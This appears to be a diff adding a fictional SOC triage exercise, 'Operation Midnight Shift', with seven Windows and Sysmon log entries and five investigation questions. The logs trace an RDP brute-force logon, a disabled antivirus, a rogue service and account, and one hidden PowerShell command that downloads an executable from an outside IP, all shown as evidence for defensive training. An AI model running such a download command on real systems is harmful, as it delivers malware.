@@ -1,0 +1,63 @@
+Scenario Briefing: "Operation Midnight Shift"
+
+• Alert Trigger: Your SIEM fires a medium-severity alert at 02:18 AM for Windows Defender Real-Time Protection Disabled on workstation HR-LAPTOP-09 (User: priya.sharma, IP: 10.10.20.45).
+• Your Goal: Review the 7 raw log entries pulled from HR-LAPTOP-09 around that timeframe, trace the attack from initial entry to persistence, and answer the 5 SOC Triage Questions at the bottom.
+
+The Evidence (Chronological Log Extract)
+
+Log #1 — Security Log | Event ID: 4625 | 02:11:04 AM
+text
+Account Name:   priya.sharma
+Logon Type:     10 (RemoteInteractive)
+Source Network Address: 10.10.50.12
+Failure Reason: Unknown user name or bad password (0xC000006A)
+(Note: This exact event repeated 38 times between 02:11:04 AM and 02:11:45 AM)
+Use code with caution.
+Log #2 — Security Log | Event ID: 4624 | 02:11:48 AM
+text
+Account Name:   priya.sharma
+Logon Type:     10 (RemoteInteractive)
+Source Network Address: 10.10.50.12
+Use code with caution.
+Log #3 — Sysmon Log | Event ID: 1 | 02:13:10 AM
+text
+ParentImage:    C:\Windows\System32\cmd.exe
+Image:          C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+CommandLine:    powershell.exe -w hidden -c "Invoke-WebRequest -Uri http://198.51.100.88/payload.exe -OutFile C:\Users\Public\svchost_update.exe"
+Use code with caution.
+Log #4 — Windows Defender Log | Event ID: 5001 | 02:14:02 AM
+text
+Message: Microsoft Defender Antivirus Real-Time Protection configuration has changed. 
+New Value: Disabled
+User: HR-LAPTOP-09\priya.sharma
+Use code with caution.
+Log #5 — System Log | Event ID: 7045 | 02:14:35 AM
+text
+Service Name:      WinDefenderUpdateSvc
+Service File Name: C:\Users\Public\svchost_update.exe
+Service Type:      user mode service
+Service Start Type: auto start
+Account Name:      LocalSystem
+Use code with caution.
+Log #6 — Sysmon Log | Event ID: 3 | 02:14:40 AM
+text
+Image:           C:\Users\Public\svchost_update.exe
+Protocol:        tcp
+SourceIp:        10.10.20.45
+DestinationIp:   198.51.100.88
+DestinationPort: 8443
+Use code with caution.
+Log #7 — Security Log | Event ID: 4720 | 02:15:12 AM
+text
+SubjectUserName: priya.sharma
+TargetUserName:  sys_backup_admin
+Use code with caution.
+
+Your SOC Triage Tasks
+
+Analyze the 7 logs above and write down your findings for these 5 investigation questions:
+1. Initial Access & Lateral Movement: How did the attacker get into HR-LAPTOP-09, and what internal IP address did they pivot from?
+2. Malware Delivery: What is the exact filename and folder path of the malicious executable downloaded onto the system?
+3. Defense Evasion: How did the attacker prevent antivirus from blocking their executable?
+4. Persistence Mechanisms (Name Both): Identify the two separate ways the attacker ensured they could maintain long-term access to this machine.
+5. Containment & IOCs: List the Indicators of Compromise (IOCs) you need to block/remove immediately (IPs, filenames, services, and rogue accounts).
